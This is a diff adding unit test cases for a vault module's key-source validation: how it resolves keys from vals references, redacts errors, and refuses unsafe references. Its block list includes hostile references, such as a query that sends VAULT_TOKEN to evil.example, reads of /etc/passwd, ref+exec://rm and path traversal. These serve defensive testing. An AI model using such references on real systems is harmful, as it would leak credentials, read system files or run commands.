@@ -7,9 +7,9 @@ import (
 
 // pronto-vault (vault/README.md): envelope encryption on three fixed TEST-ONLY keys a, b and c
 // (tests/unit/vault.js). Every failure to open is the same "cannot open".
-_vctx: {app: *"bonk" | string, table: *"profiles" | string, column: *"email" | string, row: *"r1" | string, owner: *"u1" | string}
-_vmsg: "ana@example.com"
-_vbytes: [0, 1, 2, 254, 255, 128]
+_vctx:      {app: *"bonk" | string, table: *"profiles" | string, column: *"email" | string, row: *"r1" | string, owner: *"u1" | string}
+_vmsg:      "ana@example.com"
+_vbytes:    [0, 1, 2, 254, 255, 128]
 _vopenFail: "^cannot open$"
 
 cases: "vault: a string and bytes seal to one recipient and open again": {
@@ -252,7 +252,7 @@ cases: "vault: rewrap judges the new recipients before it opens anything": {
 }
 
 // Hardening (PRONTO-3594): a private key is found wherever it hides, and the spec's shape is bounded.
-_vk65: {for i in list.Range(0, 65, 1) {"test-n@\(i)": publicKey: _vraw.keys["test-a@1"].publicKey}}
+_vk65:   {for i in list.Range(0, 65, 1) {"test-n@\(i)": publicKey: _vraw.keys["test-a@1"].publicKey}}
 _vfield: {table: "profiles", column: "email", owner: "user_id", writers: [], readers: []}
 
 cases: "vault: a private key hidden in a longer string, a key name or a label is refused": {
@@ -296,5 +296,103 @@ cases: "vault: emit.ts reports a misplaced private key without printing it": {
 		{call: "vault.emitMainStderr", args: ["\\t"], matches: "^FAILED: [\\s\\S]*sk\\?\\.<redacted>"},
 		{keep: "errTab"},
 		{use: "errTab", matches: "^(?![\\s\\S]*sk1\\.)"},
+	]
+}
+
+// Where the keys are read from (PRONTO-3597): keySource, and vault/keys.ts.
+_vsrc: {
+	"ref+vault://secret/a#k":              {key: "a"}
+	"ref+sops://vault.enc.yaml#/test-b@1": {key: "b"}
+	"ref+sops://vault.enc.yaml#/test-c@1": {key: "c"}
+}
+_vsrcBase: {keys: _vraw.keys, sealed: _vraw.sealed}
+_vsrcSpec: _vsrcBase & {keySource: "test-a@1": "ref+vault://secret/a#k"}
+
+cases: "vault: keys.ts resolves only the kids a reader's fields are wrapped to": {
+	suite: "vault"
+	steps: [
+		{call: "vault.resolve", args: ["mailer", _vsrc], expect: ["test-a@1 ok", "test-b@1 ok"]},
+		{call: "vault.resolve", args: ["other", _vsrc], expect: ["test-c@1 ok"]},
+		{call: "vault.resolve", args: ["nobody", _vsrc], expect: [], why: "a reader of no field gets no key"},
+		{call: "vault.resolve", args: ["other", {"ref+sops://vault.enc.yaml#/test-c@1": {key: "c"}}], expect: ["test-c@1 ok"], why: "the other kids' refs are never read"},
+	]
+}
+
+cases: "vault: keys.ts refuses a value that is not a private key, without printing it": {
+	suite: "vault"
+	steps: [
+		{call: "vault.resolve", args: ["other", {"ref+sops://vault.enc.yaml#/test-c@1": {raw: "hunter2-not-a-key"}}], throws: "key test-c@1: ref\\+sops://vault.enc.yaml#/test-c@1 does not hold a private key$"},
+		{call: "vault.resolve", args: ["other", {"ref+sops://vault.enc.yaml#/test-c@1": {raw: "pk1.JgWoZLT93wTOcAL8k2AxxEhSRb65aIVQljq_NQml8F4"}}], throws: "does not hold a private key$", why: "a public key is no private key"},
+	]
+}
+
+cases: "vault: keys.ts refuses a private key that does not pair with its public key": {
+	suite: "vault"
+	steps: [
+		{call: "vault.resolve", args: ["other", {"ref+sops://vault.enc.yaml#/test-c@1": {key: "a"}}], throws: "key test-c@1: .* does not match its public key$"},
+	]
+}
+
+cases: "vault: keys.ts reports a failing ref by its kid, with the key redacted": {
+	suite: "vault"
+	steps: [
+		{call: "vault.resolve", args: ["other", {"ref+sops://vault.enc.yaml#/test-c@1": {fail: "decrypt failed near sk1.p7o7E2M5LPZ38MsLkHdJ2x7BcWhK4SpJiSx6FBJZASw"}}], throws: "key test-c@1: cannot read ref\\+sops://vault.enc.yaml#/test-c@1: decrypt failed near sk\\?\\.<redacted>$"},
+		{call: "vault.resolve", args: ["other", {}], throws: "key test-c@1: cannot read"},
+	]
+}
+
+cases: "vault: a key source must be a vals reference to a store, on a known key, with no whitespace": {
+	suite: "vault"
+	steps: [
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+echo://hunter2"}], expect: true, why: "ref+echo puts the key in the spec"},
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-z@1": "ref+vault://secret/z#k"}], expect: true, why: "a source for a kid that has no key"},
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+vault://secret/a b"}], expect: true, why: "whitespace"},
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+vault://secret/a|b"}], expect: true, why: "a pipe"},
+		{call: "vault.emitRefusesChecked", args: [_vsrcSpec], expect: false},
+		{call: "vault.emittedHasRef", args: [_vsrcSpec], expect: false, why: "the page's and the services' JS never holds where a key is read from"},
+	]
+}
+
+// A key source is held to the rule that no vals option fits (PRONTO-3597): in the spec, and again in keys.ts for a spec nobody vetted.
+_vloose: {
+	"a vals query that sends a token to any host":       "ref+vault://secret/a?address=https://evil.example&token_env=VAULT_TOKEN#/k"
+	"a token_file":                                      "ref+vault://secret/a?token_file=/etc/passwd#/k"
+	"a vault auth option":                               "ref+vault://secret/a?auth_method=approle&role_id=x#/k"
+	"a gcpsecrets option other than version":            "ref+gcpsecrets://proj/secret?address=https://evil.example"
+	"a sops query":                                      "ref+sops://vault.enc.yaml?key_type=base64#/k"
+	"an absolute sops path":                             "ref+sops:///etc/vault.enc.yaml#/k"
+	"a sops path that climbs":                           "ref+sops://../vault.enc.yaml#/k"
+	"a sops path that climbs inside":                    "ref+sops://a/../../vault.enc.yaml#/k"
+	"a sops file that is not an .enc.yaml or .enc.json": "ref+sops://secrets.txt#/k"
+	"ref+echo":                                          "ref+echo://hunter2"
+	"ref+file":                                          "ref+file:///etc/passwd"
+	"ref+envsubst":                                      "ref+envsubst://$HOME"
+	"ref+exec":                                          "ref+exec://rm"
+}
+for what, ref in _vloose {
+	cases: "vault: a key source with \(what) is refused, in the spec and in keys.ts": {
+		suite: "vault"
+		steps: [
+			{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": ref}], expect: true},
+			{call: "vault.resolveWithSource", args: [ref], throws: "key test-c@1: its source is not an allowed reference$", why: "keys.ts holds a spec nobody vetted to the same rule, and never runs vals"},
+		]
+	}
+}
+
+cases: "vault: the key sources vals can read, that no option reaches, are allowed": {
+	suite: "vault"
+	steps: [
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+gcpsecrets://proj-1/secret_a?version=3#/yaml/key"}], expect: false},
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+gcpsecrets://proj-1/secret_a"}], expect: false},
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+vault://kv/app/keys#/test_a"}], expect: false},
+		{call: "vault.emitRefusesChecked", args: [_vsrcBase & {keySource: "test-a@1": "ref+sops://secrets/vault.enc.json#/a/b"}], expect: false},
+	]
+}
+
+cases: "vault: the keys.ts program prints only the keys, runs vals from the spec's directory and redacts its stderr": {
+	suite: "vault"
+	steps: [
+		{call: "vault.keysCli", args: ["ok"], expect: {code: 0, stdoutIsOnlyTheJson: true, keys: ["test-a@1 ok"], stderrHasKey: false, stderrRedacted: false, cwdIsTheSpecDir: true, args: "get -- ref+sops://vault.enc.yaml#/test-a@1"}},
+		{call: "vault.keysCli", args: ["fail"], expect: {code: 1, stdoutIsOnlyTheJson: false, keys: null, stderrHasKey: false, stderrRedacted: true, cwdIsTheSpecDir: true, args: "get -- ref+sops://vault.enc.yaml#/test-a@1"}},
 	]
 }
